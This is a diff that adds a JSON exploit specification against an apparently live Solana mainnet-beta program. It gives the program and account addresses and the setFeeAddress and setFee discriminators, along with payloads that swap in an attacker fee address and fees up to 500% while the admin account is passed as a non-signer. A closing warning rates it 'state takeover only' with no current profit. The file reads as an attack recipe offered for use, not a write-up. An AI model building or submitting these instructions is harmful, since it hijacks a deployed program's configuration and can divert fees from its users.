@@ -1,0 +1,25 @@
+{
+  "chain": "solana-mainnet-beta",
+  "program": "c7RDNLE2ptRygabJHdP8nsyKFBoYEGksrcqrtccCdsx",
+  "accounts": {
+    "data_pda": "2cdywn9izhfv5osqdWmggQadMSFN1AeExoeb1UBmURFD",
+    "admin": "EA6dbkbb9VdNYWkEUPga7Vg2hGtoS7VPHQyNisn15yyL"
+  },
+  "instructions": [
+    {
+      "name": "setFeeAddress",
+      "discriminator_hex": "474eadf740f316ac",
+      "data": "474eadf740f316ac || attackerFeeAddressPubkey(32 bytes)",
+      "accounts": ["data_pda(writable, non-signer)", "admin(readonly, NON-SIGNER)"]
+    },
+    {
+      "name": "setFee",
+      "discriminator_hex": "129a1812edd61350",
+      "data": "129a1812edd61350 || fee_u64_le(8 bytes); 100=1%, 50000=500% of positive SOL delta",
+      "accounts": ["data_pda(writable, non-signer)", "admin(readonly, NON-SIGNER)"]
+    }
+  ],
+  "fee_lamports_per_signature": 5000,
+  "expected_net_usd_now": 0,
+  "warning": "State takeover only. charge() requires a victim user signature and the program/fee flow is dormant; no current extractable value."
+}
